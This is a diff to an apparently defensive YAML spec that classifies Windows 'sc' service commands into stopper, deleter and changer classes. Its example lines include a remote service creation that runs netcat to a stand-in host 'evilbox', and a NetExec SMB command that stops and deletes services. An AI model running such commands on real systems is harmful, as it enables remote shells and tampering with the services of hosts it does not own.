@@ -8,12 +8,13 @@ operands:
   - {kind: text, repeat: true}
 classes:
   - {class: stopper, when: {valued: {"": {re: stop, ignorecase: true}}}}
-  - {class: changer, when: {valued: {"": {re: "config|create|delete|failure|sdset|start", ignorecase: true}}}}
+  - {class: deleter, when: {valued: {"": {re: delete, ignorecase: true}}}}
+  - {class: changer, when: {valued: {"": {re: "config|create|failure|sdset|start", ignorecase: true}}}}
 examples:
   - line: "sc '\\\\ws01' create svc binPath= 'nc evilbox 80'"
     contacts: [ws01, evilbox]
     runs: [sc]
     acts: {changer: [target]}
-  - line: "nxc smb 10.0.0.5 -u a -p b -x 'sc query spooler & sc stop spooler'"
+  - line: "nxc smb 10.0.0.5 -u a -p b -x 'sc query spooler & sc stop spooler & sc delete svc'"
     contacts: ["10.0.0.5"]
-    acts: {stopper: [target]}
+    acts: {stopper: [target], deleter: [target]}
